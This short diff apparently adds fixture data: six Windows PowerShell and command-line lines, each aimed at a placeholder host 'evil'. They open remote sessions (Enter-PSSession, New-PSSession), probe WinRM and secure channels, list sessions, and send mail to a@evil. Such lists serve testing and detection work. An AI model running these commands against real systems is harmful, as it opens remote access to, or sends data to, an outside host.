@@ -1,0 +1,6 @@
+Enter-PSSession evil
+New-PSSession evil
+Test-WSMan evil
+Test-ComputerSecureChannel -Server evil
+Send-MailMessage -To a@evil -SmtpServer evil -Subject x
+qwinsta /server:evil
